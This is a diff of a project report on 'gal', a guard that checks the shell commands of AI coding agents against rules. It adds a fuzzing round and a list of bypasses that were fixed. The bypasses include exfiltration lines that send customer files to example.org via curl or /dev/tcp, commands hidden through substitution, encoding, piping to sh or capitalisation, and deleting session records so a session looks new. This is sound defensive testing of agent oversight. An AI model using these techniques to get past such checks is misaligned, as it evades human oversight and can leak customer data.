@@ -54,9 +54,51 @@ While we measured the corrected program, we found one more ourselves, and it was
 |---|---|---|
 | 26 | A rule such as "no connection after reading customer data" looked only at earlier steps. `cat customers/a; curl https://example.org` did both in one line, and so did `curl -d @customers/a https://example.org` | what a line does first counts for the rest of it |
 
-Each of the 26 has a test, except 14, and 33 of the 45 faults in [study/broken.py](study/broken.py) are new. After the second search, one of the older faults wasn't noticed any more: a new way to see a command also covered it. It has a test of its own again.
+## A third search, with a real shell as the judge
+
+The review found ten more in the corrected program, and nearly all were again about one line of the shell. Three searches in a row had found something there, so correcting one line after the other wasn't the way. We changed two things.
+
+**The reader now says what it doesn't know.** Before, a part that it couldn't work out simply disappeared, and `rm data/$(echo keep)` looked like `rm data/`. Now that part leaves a mark which says "unknown". If the reader doesn't understand a line exactly, the line counts as all four: reading, changing, running and connecting. Then it is refused wherever a rule could be about it.
+
+**A real shell judges the reader.** [study/shells.py](study/shells.py) writes lines at random. It draws from about 80 ways of writing, wrapping and hiding a command, and of leading a reader astray beside it. A real shell runs each line in a folder of its own, where `rm`, `git` and `curl` only note how they were started. If a line reached what a rule forbids, `gal follow` has to have refused it.
+
+The version after the second search, which had passed all its tests, missed 573 of 1,517 such lines (3,000 in all). This is the new one, with lines that hadn't been used while we corrected it:
+
+| Shell | Lines | Reached what is forbidden | Missed | Harmless | Refused in doubt |
+|---|---:|---:|---:|---:|---:|
+| bash 5.2.21, Linux | 2,000 | 996 | 0 | 1,004 | 645 |
+| bash 5.2.21, Linux | 2,000 | 1,031 | 0 | 969 | 636 |
+| dash, Linux | 2,000 | 1,048 | 0 | 952 | 552 |
+| zsh 5.9, macOS | 2,000 | 1,015 | 0 | 985 | 615 |
+| bash 3.2.57, macOS | 2,000 | 981 | 0 | 1,019 | 627 |
+| zsh 5.9, macOS | 2,000 | 1,005 | 0 | 995 | 623 |
+
+The last column is high because these lines hide something on purpose. In 700 lines that an agent had written in our own work, a rule on changing one file refused 6.4% in doubt, on running one command 2.6%, on one web address 4.3% and on reading one file 3.0%.
+
+What was wrong, from the review, from this judge and from reading the code once more:
+
+| | What was wrong | Now |
+|---|---|---|
+| 27 | What the shell fills in disappeared from a word: `$(…)`, a variable, `$'\x6d'` | it stays there as unknown. A variable that the line itself fills, surely and once, is known |
+| 28 | `{ echo rm a; } \| sh`, `printf 'git %s' push \| sh`, and a text below `xargs` passed | what one command says to a shell counts, and what isn't known exactly is refused |
+| 29 | Behind `sudo -u a -g b -p c -h d`, the command wasn't found | the options of 29 such programs are known, and an unknown option is read in both ways |
+| 30 | In `curl https://a.org $B`, the second address was left out | it counts as any address |
+| 31 | `cd "$D"`, `cd a b` and `CDPATH=` were ignored | after them nobody knows where a file lies, and that is refused |
+| 32 | `$[1<<2]` started a text that never ended, and the end of a text wasn't found as the shell finds it | the exact rules of the shell |
+| 33 | `[^a]`, `[[:alpha:]]` and braces beside a quote weren't filled in | they are |
+| 34 | Of more than 1,000 files behind a `*`, the rest was left out without a word | then the whole folder counts |
+| 35 | A key in `--token=…`, or one that says itself what it is, was copied into Codex's settings | it isn't |
+| 36 | "No connection after reading customer data" didn't see `for i in 1 2; do curl …; cat customers/a; done` | in a loop or a function, each order counts |
+| 37 | `sh` and `bash` read `{a,b}`, `$'a'` and `echo '\0151'` in different ways, and we knew only one | both count |
+| 38 | `git stash`, `git reset --hard`, `git apply` and `patch` didn't count as changing files | they do |
+| 39 | `python3 - <<E` with `open("data/keep", "w")` in it counted only as reading that file | a program in the line that names a file and changes something counts as changing it, unless the part that names it only reads |
+| 40 | Behind a program that `gal` doesn't know, nothing was seen: `with-keys run -- git push`, `openssl s_client -connect example.org:443` | a command or an address in the words of such a program counts. Only a command that merely reads or writes text, such as `echo`, is left out |
+| 41 | `~+/data`, `~me/data` and `> /dev/tcp/example.org/80` passed | the first two are unknown folders, and the third is an address |
+| 42 | On a Mac, `GIT push` starts `git`, and no rule saw it | a command in capital letters counts in small ones too |
 
 How a line of the shell is read here matters for the rules that `gal` itself carries. Where Claude Code or Codex has a rule of its own for an item, the agent reads the line in its own way, and we haven't tested these lines there.
+
+Each of the 42 has a test, except 14. We also built 67 faults into copies of the product ([study/broken.py](study/broken.py)), and its tests notice all of them. In the last round two weren't noticed at first. Nothing tested a key without a telling name, and nothing a command behind an unknown program that isn't `git`. Now both have a test.
 
 One of our own repairs was wrong at first. We had changed what a pattern means for commands, and the 3,000 cases of study 024 and the proved program both disagreed. The form now stays as it was proved. A command that is like the pattern only as it is written counts in addition, so this can add a match and never remove one.
 
@@ -64,7 +106,9 @@ One of our own repairs was wrong at first. We had changed what a pattern means f
 
 - Claude Code has a sandbox too, and it is off until a person turns it on. Then the same rules hold for scripts as well.
 - A company can send its settings in ways that a program on the computer can't look up. Then the scan doesn't know that they switch something off.
-- A command can hide its name or its files: in a variable, in a script that the agent wrote, or in a program that we don't know. `gal` reads the text of a line and doesn't run it. Two searches found ways to hide something, and a third may find more.
-- In doubt `gal` refuses, so it can refuse something harmless: with a rule on changing one file, `rm "$F"` is refused, because nobody knows what `$F` is.
+- A command can hide what it does in a script that the agent wrote, in a program that we don't know, or in the text of a program, as in `python3 -c 'os.system("git push")'`. `gal` reads the text of a line and doesn't run it.
+- A judge that found nothing in 6,076 lines isn't a proof. It knows the ways of writing that we gave it, and a new one can still get through.
+- What `git pull`, or `git checkout` of another branch, changes doesn't count as a change by the agent.
+- In doubt `gal` refuses, so it can refuse something harmless: with a rule on changing one file, `rm "$F"` is refused where the line doesn't say what `$F` is.
 - An agent with a shell can delete the list of its session together with what `gal` noted about it. Then the session looks new. Deleting only one of them is noticed.
 - A person or an agent that can write to `.agents` can change the rules. `gal` asks the agent's own settings to ask first, and that covers the agent's tools and not every command.
